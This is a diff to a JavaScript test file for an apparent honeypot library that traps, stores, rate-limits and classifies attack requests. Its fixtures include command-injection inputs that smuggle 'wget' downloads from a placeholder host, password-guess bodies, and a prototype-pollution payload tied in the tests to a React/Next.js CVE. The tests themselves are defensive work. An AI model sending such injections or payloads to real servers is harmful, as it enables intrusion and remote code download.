@@ -7,7 +7,7 @@ import { DatabaseSync } from "node:sqlite";
 import { withLabyrinth } from "../src/index.js";
 import { payloadOf, wholeOf } from "../src/cut.js";
 import { KINDS, kindIn } from "../src/attacks.js";
-import { CVES, explain } from "../src/explain.js";
+import { CVES, WOULD, explain } from "../src/explain.js";
 import { drawPayloads, dropOldPayloads, forgetPayloads, groupPayloads, keepPayload, PAYLOADS, payloads, readPayload, readPayloads, readSources, readNewer, mostSince, drawSources, shownSafely } from "../src/payloads.js";
 
 function d1() {
@@ -223,7 +223,7 @@ test("on a real site only what was trapped is read, and nothing the site answers
   const e = env();
   const attack = (more) => post("/goform/x", "x=;wget http://192.0.2.7/a&colour=1&password=hunter2secret", more);
   // Not what its own pages and webhooks send.
-  await visit(attack({ origin: "https://shop.example" }), e);
+  await visit(attack({ origin: "https://shop.example", "sec-fetch-site": "same-origin" }), e);
   await visit(attack({ "stripe-signature": "t=1" }), e);
   assert.doesNotMatch(JSON.stringify(await readPayloads(e)), /colour/);
   await visit(attack(), e);
@@ -304,7 +304,7 @@ test("no end of password guesses never pushes out an attack, and too much is dro
   const was = { ...PAYLOADS };
   const now = Date.UTC(2026, 11, 26, 3, 17);
   const keep = (path, body, at = now) => keepPayload(e, ask(path, { body }), { sent: { bytes: new TextEncoder().encode(body), length: body.length } }, at);
-  Object.assign(PAYLOADS, { perDay: 4, perMinute: 1000 });
+  Object.assign(PAYLOADS, { perDay: [4, 4], perMinute: [1000, 1000] });
   try {
     for (let i = 0; i < 9; i++) await keep("/login", `username=admin&password=no${i}`, now - 5000 + i);
     for (let i = 0; i < 3; i++) await keep("/a", `x=;wget http://192.0.2.7/${i}${"z".repeat(3000)}`, now - 4000 + i);
@@ -324,7 +324,7 @@ test("a flood of different payloads ends at the day's most, and a database that 
   forgetPayloads();
   const e = env();
   const [day, minute] = [PAYLOADS.perDay, PAYLOADS.perMinute];
-  Object.assign(PAYLOADS, { perDay: 5, perMinute: 1000 });
+  Object.assign(PAYLOADS, { perDay: [5, 5], perMinute: [1000, 1000] });
   try {
     for (let i = 0; i < 12; i++) assert.ok(await keepPayload(e, ask(`/a?x=;wget+http://192.0.2.7/${i}`), {}));
     assert.equal(e.LABYRINTH_DB.db.prepare("SELECT count(*) AS n FROM requests").get().n, 5);
@@ -338,6 +338,30 @@ test("a flood of different payloads ends at the day's most, and a database that 
   const broken = env({ LABYRINTH_DB: { prepare: down, batch: async () => down() } });
   assert.equal((await visit(ask("/a.php?x=;wget+http://192.0.2.7/a"), broken)).status, 500);
   assert.equal(broken.rows[0].doubles[19], 0);
+});
+
+test("a tool that sends hundreds of different attacks in a minute has all of them kept", async () => {
+  forgetPayloads();
+  const e = env();
+  const now = Date.UTC(2026, 11, 26, 9, 0);
+  for (let i = 0; i < 250; i++) await keepPayload(e, ask(`/a?x=;wget+http://192.0.2.7/${i}`), {}, now + i * 200);
+  assert.equal(e.LABYRINTH_DB.db.prepare("SELECT count(*) AS n FROM requests").get().n, 250);
+});
+
+test("a look for a hole is not called an attack, also where it was kept as one before", async () => {
+  forgetPayloads();
+  const e = env();
+  const send = (body) => keepPayload(e, ask("/", { body, headers: { "next-action": "x" } }), { sent: { bytes: new TextEncoder().encode(body), length: body.length }, attack: true });
+  const id = await send("need=yes");
+  const told = (p) => explain({ kind: p.kind, text: p.core });
+  let p = await readPayload(e, id);
+  assert.deepEqual([p.kind, told(p).cves, told(p).goes], ["test", ["CVE-2025-55182"], "React and Next.js servers"]);
+  assert.equal(told(p).did, WOULD.test);
+  e.LABYRINTH_DB.db.exec("UPDATE requests SET kind = 'object'");
+  p = await readPayload(e, id);
+  assert.deepEqual([p.kind, told(p).did], ["test", WOULD.test]);
+  const real = await readPayload(e, await send('{"then":"$1:__proto__:then","_response":{"_prefix":"run()"}}'));
+  assert.deepEqual([real.kind, told(real).did], ["object", WOULD.command]);
 });
 
 test("old ones go once a day", async () => {
